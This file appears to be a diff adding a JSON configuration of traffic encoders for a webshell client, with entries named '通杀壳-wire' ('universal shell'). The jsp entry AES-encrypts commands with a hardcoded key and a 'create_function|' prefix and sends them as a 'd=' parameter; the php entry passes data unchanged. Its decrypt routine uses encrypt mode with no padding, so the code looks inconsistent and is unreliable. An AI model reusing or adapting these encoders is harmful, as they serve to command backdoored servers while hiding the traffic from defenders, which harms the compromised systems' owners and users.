@@ -1,0 +1,16 @@
+[
+ {
+  "id": 39,
+  "name": "通杀壳-wire",
+  "type": "jsp",
+  "encode": "\tpublic byte[] Encrypt(byte[] data) throws Exception\n\t{\n\t\tString k=\"e45e329feb5d925b\";\n\t\tString src=new String(data, java.nio.charset.Charset.defaultCharset());\n\t\tjavax.crypto.Cipher c=javax.crypto.Cipher.getInstance(\"AES/CBC/PKCS5Padding\");\n\t\tc.init(javax.crypto.Cipher.ENCRYPT_MODE,new javax.crypto.spec.SecretKeySpec(k.getBytes(\"UTF-8\"),\"AES\"),new javax.crypto.spec.IvParameterSpec(new byte[16]));\n\t\tbyte[] enc=c.doFinal((\"create_function|\"+src).getBytes(java.nio.charset.Charset.defaultCharset()));\n\t\tString b64=java.util.Base64.getEncoder().encodeToString(enc);\n\t\treturn (\"d=\"+java.net.URLEncoder.encode(b64,\"UTF-8\")).getBytes(\"US-ASCII\");\n\t}",
+  "decode": "\tpublic byte[] Decrypt(byte[] data) throws Exception\n\t{\n\t\tString k=\"e45e329feb5d925b\";\n\t\tString hexResp=new String(data,\"US-ASCII\").trim();\n\t\tjava.io.ByteArrayOutputStream bo1=new java.io.ByteArrayOutputStream();\n\t\tfor (int i=0;i+1<hexResp.length();i+=2)\n\t\t{\n\t\t\tString p=hexResp.substring(i,i+2);\n\t\t\tif (!p.matches(\"[0-9a-fA-F]{2}\")) break;\n\t\t\tbo1.write(Integer.parseInt(p,16));\n\t\t}\n\t\tbyte[] y=bo1.toByteArray();\n\t\tjavax.crypto.Cipher c=javax.crypto.Cipher.getInstance(\"AES/CBC/NoPadding\");\n\t\tc.init(javax.crypto.Cipher.ENCRYPT_MODE,new javax.crypto.spec.SecretKeySpec(k.getBytes(\"UTF-8\"),\"AES\"),new javax.crypto.spec.IvParameterSpec(new byte[16]));\n\t\tbyte[] x=c.doFinal(y);\n\t\tString t=new String(x,\"US-ASCII\");\n\t\tString hx=t.replaceAll(\"[^0-9a-fA-F].*$\",\"\");\n\t\tjava.io.ByteArrayOutputStream bo2=new java.io.ByteArrayOutputStream();\n\t\tfor (int i=0;i+1<hx.length();i+=2)\n\t\t{\n\t\t\tString p=hx.substring(i,i+2);\n\t\t\tif (!p.matches(\"[0-9a-fA-F]{2}\")) break;\n\t\t\tbo2.write(Integer.parseInt(p,16));\n\t\t}\n\t\treturn bo2.toByteArray();\n\t}"
+ },
+ {
+  "id": 40,
+  "name": "通杀壳-wire",
+  "type": "php",
+  "encode": "\tfunction encrypt($data)\n\t{\n\t\treturn $data;\n\t}",
+  "decode": "\tfunction decrypt($data)\n\t{\n\t\treturn $data;\n\t}"
+ }
+]
